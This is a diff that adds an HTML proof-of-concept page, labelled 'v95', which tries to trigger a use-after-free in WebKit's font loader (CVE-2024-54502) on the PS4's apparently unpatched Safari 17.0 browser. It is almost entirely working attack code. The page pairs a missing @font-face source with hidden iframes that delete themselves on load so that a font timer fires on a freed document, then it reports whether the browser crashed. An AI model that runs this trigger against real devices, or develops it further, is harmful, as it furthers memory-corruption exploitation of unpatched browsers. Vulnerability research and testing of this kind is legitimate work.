@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html><head><title>v95 CVE-2024-54502 FontLoader UAF</title>
+<style>
+body{background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap}
+@font-face {
+  font-family: 'uaf';
+  src: url(doesnotexist.ttf);
+}
+</style>
+</head>
+<body style="font-family: 'uaf', monospace;">
+<div id="out"></div>
+<script>
+var log = '';
+function p(s) { log += s + '\n'; document.getElementById('out').textContent = log; }
+p('BUILD:v95 CVE-2024-54502 DocumentFontLoader UAF');
+p('WebKit bug 281912 - fontLoadingTimerFired UAF');
+p('Fixed in Safari 18.2 (Dec 2024)');
+p('PS4 is on Safari 17.0 - should be UNPATCHED');
+p('');
+p('Loading iframes that self-destruct on load...');
+
+// Create iframes that load the helper (which also uses @font-face 'uaf')
+// and immediately remove themselves when loaded.
+// This causes the iframe Document to lose all references.
+// fontLoadingTimerFired() will then fire on the freed Document.
+
+var count = 0;
+
+function createFrame(id) {
+  var f = document.createElement('iframe');
+  f.id = id;
+  f.style.display = 'none';
+  f.onload = function() {
+    p('iframe ' + id + ' loaded - removing...');
+    f.parentNode.removeChild(f);
+    count++;
+    p('iframe ' + id + ' removed (count=' + count + ')');
+  };
+  f.src = 'test95helper.html';
+  document.body.appendChild(f);
+}
+
+createFrame('uaf_a');
+createFrame('uaf_b');
+
+// Also try with more iframes to increase UAF chance
+setTimeout(function() {
+  createFrame('uaf_c');
+  createFrame('uaf_d');
+}, 50);
+
+setTimeout(function() {
+  createFrame('uaf_e');
+  createFrame('uaf_f');
+}, 100);
+
+// If we get here, no crash
+setTimeout(function() {
+  p('');
+  p('Removed ' + count + ' iframes');
+  p('Waiting for fontLoadingTimer to fire...');
+}, 500);
+
+setTimeout(function() {
+  p('');
+  p('If you see this, the crash did NOT happen.');
+  p('=== SURVIVED ===');
+}, 3000);
+</script></body></html>
